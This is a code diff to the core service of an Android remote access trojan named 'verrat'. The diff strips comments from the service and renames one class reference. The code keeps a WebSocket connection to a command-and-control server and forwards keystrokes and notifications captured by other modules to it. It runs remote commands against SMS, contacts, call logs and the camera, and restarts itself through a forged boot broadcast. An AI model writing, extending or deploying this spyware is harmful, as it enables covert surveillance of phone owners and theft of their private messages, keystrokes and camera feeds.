@@ -21,11 +21,6 @@ import com.verrat.client.utils.SocketClient;
 import org.json.JSONArray;
 import org.json.JSONObject;
 
-/**
- * Core foreground service: maintains WebSocket connection to C2,
- * dispatches incoming commands to the appropriate module.
- * Receives keylog and notification broadcasts and forwards to C2.
- */
 public class RatService extends Service {
 
     private static final String TAG     = "RatService";
@@ -37,7 +32,6 @@ public class RatService extends Service {
     private Thread                reconnectThread;
     private volatile boolean      running = true;
 
-    // modules
     private SmsModule        smsModule;
     private ContactsModule   contactsModule;
     private CallsModule      callsModule;
@@ -49,7 +43,6 @@ public class RatService extends Service {
     private PhoneDataModule  phoneDataModule;
     private RootChecker      rootChecker;
 
-    // broadcast receivers
     private BroadcastReceiver keylogReceiver;
     private BroadcastReceiver notifReceiver;
 
@@ -108,7 +101,6 @@ public class RatService extends Service {
         rootChecker     = new RootChecker();
     }
 
-    /** Forward keylog broadcasts from KeyloggerService to C2. */
     private void registerKeylogReceiver() {
         keylogReceiver = new BroadcastReceiver() {
             @Override
@@ -129,7 +121,6 @@ public class RatService extends Service {
             new IntentFilter(KeyloggerService.ACTION));
     }
 
-    /** Forward notification broadcasts from NotificationListenerService to C2. */
     private void registerNotifReceiver() {
         notifReceiver = new BroadcastReceiver() {
             @Override
@@ -147,10 +138,9 @@ public class RatService extends Service {
             }
         };
         registerLocalReceiver(notifReceiver,
-            new IntentFilter(com.verrat.client.modules.NotificationListenerService.ACTION));
+            new IntentFilter(NotifListenerService.ACTION));
     }
 
-    /** Registers a receiver with the correct exported flag for the API level. */
     private void registerLocalReceiver(BroadcastReceiver receiver, IntentFilter filter) {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             registerReceiver(receiver, filter, Context.RECEIVER_NOT_EXPORTED);
@@ -182,10 +172,9 @@ public class RatService extends Service {
             regPayload,
             this::onCommand
         );
-        socket.connect(); // blocks until disconnect
+        socket.connect();
     }
 
-    /** Called by SocketClient on each incoming command. */
     private void onCommand(String cmd, JSONObject args) {
         try {
             switch (cmd) {
@@ -218,7 +207,6 @@ public class RatService extends Service {
                     cameraModule.startStream(args.optString("facing", "front"), socket);
                     break;
                 case "start_screen_stream":
-                    // MediaProjection requires user-interaction token; notify C2 instead
                     socket.emitData("notification", new JSONArray()
                         .put(new JSONObject()
                             .put("app", "verrat")
@@ -269,7 +257,6 @@ public class RatService extends Service {
         safeUnregister(notifReceiver);
         if (socket != null) socket.disconnect();
         if (wakeLock != null && wakeLock.isHeld()) wakeLock.release();
-        // re-schedule via BootReceiver broadcast
         Intent restart = new Intent(this, BootReceiver.class);
         restart.setAction("android.intent.action.BOOT_COMPLETED");
         sendBroadcast(restart);
